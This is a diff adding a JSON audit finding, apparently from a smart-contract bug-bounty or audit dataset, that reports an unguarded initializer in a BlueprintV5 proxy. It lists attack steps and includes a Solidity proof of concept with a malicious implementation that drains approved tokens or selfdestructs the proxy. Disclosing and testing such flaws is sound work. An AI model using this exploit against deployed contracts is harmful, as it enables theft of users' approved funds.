@@ -1,0 +1,47 @@
+{
+ "report_id": "9014",
+ "claimed_severity": "High",
+ "title": "Unprotected reinitializer in BlueprintV5 allows arbitrary delegatecall and selfdestruct of proxy, draining all approved funds",
+ "target_contracts": [
+  "BlueprintV5",
+  "Blueprint",
+  "BlueprintCore",
+  "Payment"
+ ],
+ "target_functions": [
+  "initialize",
+  "_authorizeUpgrade",
+  "payWithERC20",
+  "createAgentWithToken",
+  "userTopUp"
+ ],
+ "preconditions": [
+  "BlueprintV5 is deployed as a proxy and initialize() has not yet been called, or the attacker can call it again due to the missing initializer guard",
+  "The proxy holds ERC20 token approvals from users (e.g., via payWithERC20 in Payment.sol)",
+  "The attacker has a malicious implementation contract with a selfdestruct or token-draining delegatecall"
+ ],
+ "attacker_capabilities": [
+  "any EOA",
+  "can front-run the legitimate initialize() transaction",
+  "can deploy a malicious implementation contract"
+ ],
+ "attack_steps": [
+  "Attacker observes the deployment of the BlueprintV5 proxy",
+  "Attacker calls initialize() with a high gas price, becoming owner",
+  "Attacker deploys a malicious implementation contract containing a selfdestruct function",
+  "Attacker calls upgradeToAndCall(maliciousImplementation, data)",
+  "The proxy delegatecalls the malicious implementation, which executes selfdestruct or transfers all approved tokens to the attacker",
+  "The proxy is destroyed and all user funds are lost"
+ ],
+ "claimed_impact": "Permanent loss of all ERC20 tokens approved to the BlueprintV5 contract and complete bricking of the protocol; users who approved the contract for payWithERC20 can have their entire balances drained.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "// Attacker contract\ncontract MaliciousImpl {\n    function drain(address token, address from, address to) external {\n        IERC20(token).transferFrom(from, to, IERC20(token).balanceOf(from));\n    }\n    function kill() external {\n        selfdestruct(payable(msg.sender));\n    }\n}\n\n// In test inheriting BlueprintTest\nfunction testExploit() public {\n    address attacker = address(0xBEEF);\n    vm.prank(attacker);\n    blueprint.initialize(); // attacker becomes owner\n    MaliciousImpl impl = new MaliciousImpl();\n    vm.prank(attacker);\n    blueprint.upgradeToAndCall(address(impl), abi.encodeWithSignature(\"kill()\"));\n    // proxy selfdestructs\n}",
+ "report_functions": [
+  "_authorizeUpgrade",
+  "createAgentWithToken",
+  "initialize",
+  "payWithERC20",
+  "userTopUp"
+ ]
+}
